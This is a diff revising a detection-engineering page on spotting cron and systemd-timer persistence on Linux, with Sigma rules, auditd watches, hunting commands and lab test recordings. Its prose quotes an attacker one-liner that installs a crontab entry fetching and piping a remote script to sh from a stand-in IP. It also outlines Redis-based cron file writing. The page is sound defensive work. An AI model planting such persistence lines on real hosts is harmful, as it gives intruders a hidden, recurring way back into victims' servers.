@@ -11,15 +11,15 @@ Source: https://detection.studio/docs/deeper/cron-persistence
 
 ## Logs to collect
 
-| Log | Setting |
-| --- | --- |
-| Linux file creation | Sysmon for Linux event 11, or an EDR sensor |
+| Log | Written when | Setting |
+| --- | --- | --- |
+| [Linux file creation](https://detection.studio/docs/sources/linux-macos#linux-file-creation) | A program creates a new regular file through `open`, `openat` or `creat` | Sysmon for Linux event 11, which covers new files only, or an EDR sensor |
 
 ## Persistence without root
 
 Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, `(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -`, which needs no privileges because every user may own a crontab. A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
 
-Both leave the same trace on disk, a new file in a directory the scheduler reads. That makes `file_event` from Sysmon for Linux, Elastic Defend or auditd the source to build on. One rule catches the `crontab` command, an `echo >>` into `/etc/cron.d/` and a dropped timer unit, while a process rule has to guess every command that might write those files.
+Both leave the same trace on disk, a new file in a directory the scheduler reads. That makes `file_event` from Sysmon for Linux or Elastic Defend the source to build on. One rule catches the `crontab` command, a new file in `/etc/cron.d/` and a dropped timer unit, while a process rule has to guess every command that might write those files. Sysmon for Linux reports [new files only](https://detection.studio/docs/sources/linux-macos#linux-file-creation). For lines appended to a file that already exists, put an auditd `-p wa` watch on `/etc/crontab`, `/etc/cron.d/` and the other cron directories that your configuration management rarely touches, and alert on the watch's key next to this rule.
 
 | Scheduler | Files the attacker writes | Who can write them |
 | --- | --- | --- |
@@ -123,21 +123,21 @@ filter:
   condition: not selection
 ```
 
-The filter matches the writer's full path, so the copy of `dpkg` in `/tmp` still alerts. The package-manager exclusion stays in the filter file rather than in the rule. SigmaHQ's own inline exclusion names four exact files and would need editing every time a package ships a new cron script. If your sensor reports the temporary name that `crontab` writes before it renames the file into place, the prefix match still holds, since that temporary file is written to the same spool directory.
+The filter matches the writer's full path, so the copy of `dpkg` in `/tmp` still alerts. The package-manager exclusion stays in the filter file rather than in the rule. SigmaHQ's own inline exclusion names four exact files and would need editing every time a package ships a new cron script. The prefix match also holds when Sysmon for Linux names the temporary file that `crontab` writes before renaming it into place, since both are in the same spool directory.
 
 ## Cron's own log line
 
-Hosts without a file sensor still have one signal. When `crontab` installs a new table, cron writes a `REPLACE` line to syslog (`/var/log/cron` on Red Hat, `/var/log/syslog` on Debian), and SigmaHQ's [Modifying Crontab](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/cron/lnx_cron_crontab_file_modification.yml) matches that keyword. It misses files dropped straight into `/etc/cron.d/` and every systemd timer, so treat it as the fallback for appliances that cannot run an agent.
+Hosts without a file sensor still have one signal. When `crontab` installs a new table, it writes a `REPLACE` line to syslog (`/var/log/cron` on Red Hat, `/var/log/syslog` on Debian), and SigmaHQ's [Modifying Crontab](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/cron/lnx_cron_crontab_file_modification.yml) matches that keyword. It misses files dropped straight into `/etc/cron.d/` and every systemd timer, so treat it as the fallback for appliances that cannot run an agent.
 
 ## Severity and hunting
 
-If your fleet runs on Puppet or Ansible, a new crontab owned by root is routine. Keep this rule at medium. You can add a second rule at high that adds `User` values for web and database service accounts. A crontab for `www-data` or `apache` has no innocent explanation on a server built by configuration management.
+If your fleet runs on Puppet or Ansible, a new crontab owned by root is routine. Keep this rule at medium and add a second one at high with `User` values for web and database service accounts. Baseline application jobs first, as [Nextcloud's admin manual](https://docs.nextcloud.com/server/stable/admin_manual/configuration_server/background_jobs_configuration.html) runs its background jobs from the web server user's crontab.
 
-For a one-off hunt across hosts without a file sensor, you can list what already exists. `systemctl list-timers --all` and `ls -la /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null` show the system side, and `find / -path '*/systemd/user/*.timer' 2>/dev/null` finds user timers that `list-timers` only shows when you run it as their owner. You should read any entry that runs `curl`, `wget` or a file in `/tmp` or `/dev/shm` line by line.
+For a one-off hunt across hosts without a file sensor, list what already exists. `systemctl list-timers --all` and `ls -la /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null` show the system side, and `find / -path '*/systemd/user/*.timer' 2>/dev/null` finds user timers, which `list-timers` only shows with `--user` when you run it as their owner. Read any entry that runs `curl`, `wget` or a file in `/tmp` or `/dev/shm` line by line.
 
 ## Hunting tips
 
-Elastic's [systemd timer hunt](https://github.com/elastic/detection-rules/blob/main/hunting/linux/queries/persistence_via_systemd_timers.toml) watches more directories than the timer row above. It adds `/etc/systemd/user/`, `/run/systemd/system/`, `~/.local/share/systemd/user/` and the generator directories such as `/etc/systemd/system-generators/`. A generator is a program systemd runs at boot to write units, so a file dropped there needs no `.timer` suffix at all. Elastic's `at` rule watches `/var/spool/cron/atjobs/` and `/var/spool/atjobs/`. The first sits under the spool prefix this page alerts on, the second doesn't.
+Elastic's [systemd timer hunt](https://github.com/elastic/detection-rules/blob/main/hunting/linux/queries/persistence_via_systemd_timers.toml) watches more directories than the timer row above. It adds `/etc/systemd/user/`, `/run/systemd/system/`, `~/.local/share/systemd/user/` and the generator directories such as `/etc/systemd/system-generators/`. A generator is a small program systemd runs at boot to write units, so a file dropped there needs no `.timer` suffix at all. Elastic's `at` rule watches `/var/spool/cron/atjobs/` and `/var/spool/atjobs/`. The first sits under the spool prefix this page alerts on, the second doesn't.
 
 The writer can be a server process instead of a shell. Elastic's [RedisRaider rule](https://github.com/elastic/detection-rules/blob/main/rules/network/persistence_potential_redis_config_set_cron_persistence.toml) describes attackers pointing an exposed Redis server's `CONFIG SET dir` at `/etc/cron.d` or `/var/spool/cron`, setting `dbfilename`, storing the payload with `SET` and flushing it with `BGSAVE`. On a file sensor that shows up as a cron file written by `redis-server`, so add a selection for writers like `redis-server` and your web server at critical, outside the filter file. Datadog's report says the campaign gave the key a short expiry, so the Redis data itself may hold nothing by the time you look.
 
@@ -155,6 +155,14 @@ echo root | sudo tee -a /etc/cron.allow
 Invoke-AtomicTest T1053.003 -TestGuids 078e69eb-d9fb-450e-b9d0-2e118217c846
 Invoke-AtomicTest T1053.006 -TestGuids f4983098-bb13-44fb-9b2c-46149961807b
 ```
+
+## Recordings in Labs
+
+| Atomic Red Team test | Rules matched |
+| --- | --- |
+| [Cron - Add script to /etc/cron.d folder](https://detection.studio/labs/replay?test=T1053.003-3) | 2, up to medium |
+| [Cron - Add script to /var/spool/cron/crontabs/ folder](https://detection.studio/labs/replay?test=T1053.003-4) | 2, up to medium |
+| [Create Systemd Service and Timer](https://detection.studio/labs/replay?test=T1053.006-1) | 2, up to medium |
 
 ## Sigma rules on GitHub
 
